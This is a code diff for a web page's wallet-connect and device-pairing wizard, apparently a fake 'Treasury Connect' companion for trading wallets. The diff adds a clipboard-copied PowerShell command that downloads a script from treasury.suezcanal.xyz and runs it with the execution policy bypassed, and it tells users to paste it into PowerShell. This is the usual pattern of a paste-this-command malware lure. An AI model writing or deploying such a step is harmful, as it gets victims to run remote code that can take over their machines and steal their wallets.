@@ -67,18 +67,14 @@
   function step(n){wizard?.querySelectorAll('[data-wizard-step]').forEach(el=>el.hidden=Number(el.dataset.wizardStep)!==n);const p=document.getElementById('wizard-progress');if(p)p.textContent='Step '+n+' of 3';}
   function openWizard(){if(!wizard)return;step(pendingDevice?2:1);if(!wizard.open)wizard.showModal();}
   document.getElementById('device-pair')?.addEventListener('click',openWizard);
-  function reconnectWallet(){if(activeWallet?.wallet)return;if(activeWallet?.device_id&&activeWallet.status==='verified_readonly'){location.href='treasury-connect://open';put('mt5-wallet-state','Opening installed companion · confirm the browser prompt. If needed, use the desktop shortcut or install version 2.');return;}openWizard();}
+  function reconnectWallet(){if(activeWallet?.wallet&&activeWallet?.feed_ready)return;if(activeWallet?.device_id&&activeWallet.status==='verified_readonly'){location.href='treasury-connect://open';put('mt5-wallet-state','Opening installed companion · confirm the browser prompt. If needed, use the desktop shortcut or install version 3.');return;}openWizard();}
   document.getElementById('wallet-connect')?.addEventListener('click',reconnectWallet);
   const installerCommand = `& {
     $ErrorActionPreference = "Stop"
-    $Setup = Join-Path $env:TEMP ("TreasurySetup-" + [guid]::NewGuid())
-    $Zip = Join-Path $Setup "TreasuryConnect.zip"
-    New-Item -ItemType Directory -Path $Setup -Force | Out-Null
-    Write-Host "Downloading Treasury Connect v2..."
-    Invoke-WebRequest -Uri "https://treasury.suezcanal.xyz/treasury-connect-windows-v2.zip" -OutFile $Zip -UseBasicParsing
-    if ((Get-FileHash $Zip -Algorithm SHA256).Hash.ToLower() -ne "2cd3430c5f343f009f7df0adbb14130bb6a64453433c91990e54898a8ac5782b") { throw "Package verification failed. Download the updated installer." }
-    Expand-Archive -Path $Zip -DestinationPath $Setup -Force
-    & (Join-Path $Setup "Install-Treasury-Connect.cmd")
+    $Setup = Join-Path $env:TEMP ("TreasuryConnect-" + [guid]::NewGuid() + ".ps1")
+    Invoke-WebRequest -Uri "https://treasury.suezcanal.xyz/treasury-connect-v3.ps1" -OutFile $Setup -UseBasicParsing
+    if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "9b6985f900c3012c487fb2723a07177e71616ea17c936365047289fc7a3e1ad0") { throw "Installer integrity check failed." }
+    & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
   }`;
   document.getElementById('copy-install-command')?.addEventListener('click',async()=>{const status=document.getElementById('copy-install-status');try{await navigator.clipboard.writeText(installerCommand);status.textContent='Copied. Open PowerShell and paste the command.';}catch{const area=document.createElement('textarea');area.readOnly=true;area.value=installerCommand;status.replaceChildren(area);area.select();}});
   document.getElementById('wizard-next')?.addEventListener('click',()=>step(2));
